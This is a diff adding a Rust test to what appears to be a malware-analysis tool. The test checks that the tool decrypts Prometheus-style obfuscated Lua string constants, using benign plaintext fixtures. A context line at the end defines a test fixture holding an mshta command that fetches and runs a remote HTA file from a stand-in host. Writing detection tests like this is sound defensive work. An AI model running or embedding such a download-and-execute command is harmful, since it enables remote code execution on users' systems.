@@ -935,6 +935,94 @@ local raw = [[\065]]
     );
 }
 
+#[test]
+fn lua_prometheus_constants_recover_decoded_lua_layer() {
+    let analyzer = UnifiedSourceAnalyzer::for_file_type(&FileType::Lua).unwrap();
+    // Same independent-key Prometheus test fixture structure used in
+    // `unpack::lua_constants`: proves `UnifiedSourceAnalyzer` hands the
+    // pre-parsed Lua AST to `unpack::lua_constants::decode` and emits a
+    // `FileType::Lua` decoded layer with the recovered strings.
+    let mut source = String::from(
+        "local function evolve() return (state*5+12345678901)%(2^45) end \
+         local function smallstep() return (small*3)%257 end \
+         local function recipe() local r=small%32 local shift=2^(13-r) return (state%4294967296)%256 end \
+         local function init(seed) local a=seed%(2^45) local b=seed%255+2 local feedback=73 return a,b,feedback end ",
+    );
+    let cipher_stream = |seed: f64, len: usize| -> Vec<u8> {
+        let modulo = |a: f64, b: f64| a - (a / b).floor() * b;
+        let mut s45 = modulo(seed, 35_184_372_088_832.);
+        let mut s8 = modulo(seed, 255.) + 2.;
+        let mut out = Vec::with_capacity(len);
+        while out.len() < len {
+            s45 = modulo(s45 * 5. + 12_345_678_901., 35_184_372_088_832.);
+            for _ in 0..256 {
+                s8 = modulo(s8 * 3., 257.);
+                if (s8 - 1.).abs() > f64::EPSILON {
+                    break;
+                }
+            }
+            let r = modulo(s8, 32.);
+            let tmp = (s45 / 2f64.powf(13. - (s8 - r) / 32.)).floor();
+            let n = modulo(tmp, 4_294_967_296.) / 2f64.powf(r);
+            let rnd = (modulo(n, 1.) * 4_294_967_296.).floor() + n.floor();
+            let low = modulo(rnd, 65536.);
+            let high = (rnd - low) / 65536.;
+            let bytes = [
+                modulo(high / 256., 256.) as u8,
+                modulo(high, 256.) as u8,
+                modulo(low / 256., 256.) as u8,
+                modulo(low, 256.) as u8,
+            ];
+            out.extend(bytes.into_iter().take(len - out.len()));
+        }
+        out
+    };
+    for (i, plain) in [
+        "alpha independent constant",
+        "beta independent constant",
+        "gamma independent constant",
+        "delta independent constant",
+    ]
+    .iter()
+    .enumerate()
+    {
+        let seed = 817_263_541_209. + i as f64 * 111.;
+        let stream = cipher_stream(seed, plain.len());
+        let mut prev = 73u8;
+        let encrypted: Vec<u8> = plain
+            .bytes()
+            .zip(stream)
+            .map(|(a, b)| {
+                let v = a.wrapping_sub(b).wrapping_sub(prev);
+                prev = a;
+                v
+            })
+            .collect();
+        let escaped: String = encrypted.iter().map(|b| format!("\\{b:03}")).collect();
+        source.push_str(&format!(
+            "local result{i}=cache[decode(\"{escaped}\",{seed})] "
+        ));
+    }
+    let report = analyzer.analyze_source(Path::new("obfuscated.lua"), &source);
+    let layer = report
+        .files
+        .iter()
+        .find(|f| {
+            f.file_type == "lua"
+                && f.encoding
+                    .as_ref()
+                    .is_some_and(|e| e.iter().any(|s| s == "lua-constant-strings"))
+        })
+        .expect("expected decoded lua-constant-strings layer");
+    assert!(
+        layer
+            .strings
+            .iter()
+            .any(|s| s.value.as_ref() == "gamma independent constant"),
+        "expected recovered string in decoded Lua layer"
+    );
+}
+
 /// The hex/XOR fixture `unpack::js_xor_command` recovers: an `mshta` command
 /// line run through `child_process.exec`.
 const XOR_COMMAND: &str = "mshta https://program.fixturetests.net/control.hta";
